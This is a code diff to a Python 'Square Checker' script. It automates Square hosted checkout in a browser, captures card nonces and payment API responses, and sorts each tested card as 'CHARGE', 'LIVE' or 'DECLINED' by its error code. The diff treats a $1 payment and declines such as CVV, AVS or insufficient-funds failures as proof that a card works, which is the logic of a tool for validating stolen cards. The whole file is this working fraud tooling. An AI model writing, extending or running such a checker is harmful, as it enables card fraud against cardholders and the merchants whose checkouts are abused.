@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  main.py — Square Checker (Railway-ready, final + API capture)
+#  main.py — Square Checker (Railway-ready, final)
 # ============================================================
 
 import asyncio
@@ -34,6 +34,7 @@ class SquareChecker:
         )
         self.checkout_url = None
         self.merchant_id = None
+        self.location_id = None
         self.order_id = None
 
     def _log(self, msg):
@@ -136,7 +137,8 @@ class SquareChecker:
 
                 page = await ctx.new_page()
                 captured = {"nonce": None}
-                response_data = {"checkout_response": None, "errors": []}
+                response_data = {"checkout_response": None, "errors": [],
+                                 "payment_status": None, "payment_id": None}
 
                 async def on_request(req):
                     if "pci-connect.squareup.com" in req.url and "card-nonce" in req.url:
@@ -151,22 +153,30 @@ class SquareChecker:
 
                 async def on_response(resp):
                     try:
-                        if "checkout.square.site/api/soc-platform" in resp.url and "/checkout" in resp.url:
+                        url = resp.url
+                        if "checkout.square.site/api/soc-platform" in url and "/checkout" in url:
                             body = await resp.text()
-                            response_data["checkout_response"] = body
-                            self._log(f"[API] response: {body[:1000]}")
-                            try:
-                                import json as _json
-                                j = _json.loads(body)
-                                errs = j.get("errors", [])
-                                for e in errs:
-                                    response_data["errors"].append({
-                                        "code": e.get("code"),
-                                        "detail": e.get("detail"),
-                                        "category": e.get("category"),
-                                    })
-                            except Exception:
-                                pass
+                            # نمسك بس الـ payment response
+                            if '"payment"' in body or '"errors"' in body:
+                                response_data["checkout_response"] = body
+                                self._log(f"[API] PAYMENT response captured ({len(body)} chars)")
+                                self._log(f"[API] body: {body[:2000]}")
+                                try:
+                                    import json as _json
+                                    j = _json.loads(body)
+                                    errs = j.get("errors", [])
+                                    for e in errs:
+                                        response_data["errors"].append({
+                                            "code": e.get("code"),
+                                            "detail": e.get("detail"),
+                                            "category": e.get("category"),
+                                        })
+                                    payment = j.get("payment", {})
+                                    if payment:
+                                        response_data["payment_status"] = payment.get("status")
+                                        response_data["payment_id"] = payment.get("id")
+                                except Exception:
+                                    pass
                     except Exception:
                         pass
 
@@ -316,11 +326,11 @@ class SquareChecker:
                     return {"ok": False, "status": "ERROR",
                             "message": "submit button not found"}
 
-                # ---- wait for API response ----
+                # ---- wait for payment response ----
                 for i in range(60):
                     await page.wait_for_timeout(1000)
                     if response_data["checkout_response"]:
-                        self._log("API response captured")
+                        self._log("PAYMENT response captured")
                         break
                     try:
                         body = await page.text_content("body") or ""
@@ -345,43 +355,48 @@ class SquareChecker:
                         errors = j.get("errors", [])
                         payment = j.get("payment", {})
                         p_status = (payment.get("status") or "").upper()
-                        
-                        if p_status in ("COMPLETED", "APPROVED"):
+
+                        # CHARGE = COMPLETED/APPROVED
+                        if p_status in ("COMPLETED", "APPROVED", "CAPTURED"):
                             return {
-                                "ok": True, "status": "APPROVED",
-                                "message": f"Payment {p_status}",
+                                "ok": True, "status": "CHARGE",
+                                "message": f"CHARGE 1.00$ ({p_status})",
                                 "nonce": captured["nonce"],
-                                "raw_text": response_data["checkout_response"][:500],
                                 "payment_id": payment.get("id"),
+                                "raw_text": response_data["checkout_response"][:500],
                             }
-                        elif errors:
+
+                        if errors:
                             first = errors[0]
-                            code = first.get("code", "UNKNOWN")
+                            code = (first.get("code") or "").upper()
                             detail = first.get("detail", "")
-                            
-                            if code in ("INSUFFICIENT_FUNDS",):
+
+                            LIVE_CODES = {
+                                "INSUFFICIENT_FUNDS", "TRANSACTION_LIMIT",
+                                "CARDHOLDER_INSUFFICIENT_PERMISSIONS", "PAN_FAILURE",
+                                "INVALID_ACCOUNT", "EXPIRATION_FAILURE",
+                                "INVALID_EXPIRATION", "CVV_FAILURE", "CVV2_FAILURE",
+                                "ADDRESS_VERIFICATION_FAILURE", "AVS_FAILURE",
+                            }
+                            DECLINED_CODES = {
+                                "GENERIC_DECLINE", "CARD_EXPIRED", "EXPIRED_CARD",
+                                "INVALID_CARD", "INVALID_CARD_NUMBER",
+                                "UNSUPPORTED_CARD", "DO_NOT_HONOR",
+                            }
+
+                            if code in LIVE_CODES:
                                 ok, status = True, "LIVE"
-                            elif code in ("CVV_FAILURE", "CVV2_FAILURE", "INVALID_CVV"):
-                                ok, status = True, "LIVE"
-                            elif code in ("ADDRESS_VERIFICATION_FAILURE", "AVS_FAILURE"):
-                                ok, status = True, "LIVE"
-                            elif code in ("TRANSACTION_LIMIT",):
-                                ok, status = True, "LIVE"
-                            elif code in ("INVALID_CARD", "INVALID_CARD_NUMBER", "UNSUPPORTED_CARD"):
-                                ok, status = False, "DECLINED"
-                            elif code in ("CARD_EXPIRED", "EXPIRED_CARD"):
-                                ok, status = False, "DECLINED"
-                            elif code in ("GENERIC_DECLINE", "CARD_DECLINED", "DO_NOT_HONOR"):
+                            elif code in DECLINED_CODES:
                                 ok, status = False, "DECLINED"
                             else:
                                 ok, status = False, "DECLINED"
-                            
+
                             return {
                                 "ok": ok, "status": status,
                                 "message": f"{code}: {detail}" if detail else code,
                                 "nonce": captured["nonce"],
-                                "raw_text": response_data["checkout_response"][:500],
                                 "payment_id": payment.get("id"),
+                                "raw_text": response_data["checkout_response"][:500],
                             }
                     except Exception as e:
                         self._log(f"api parse error: {e}")
@@ -395,7 +410,7 @@ class SquareChecker:
                 if any(k in low for k in ("thank you", "payment successful",
                                            "order confirmed", "receipt",
                                            "payment complete")):
-                    status, ok, message = "APPROVED", True, "Payment approved"
+                    status, ok, message = "CHARGE", True, "Payment approved"
                 elif "please fill out required" in low:
                     status, ok, message = "ERROR", False, "Required field missing"
                 elif any(k in low for k in ("declined", "incorrect", "failed",
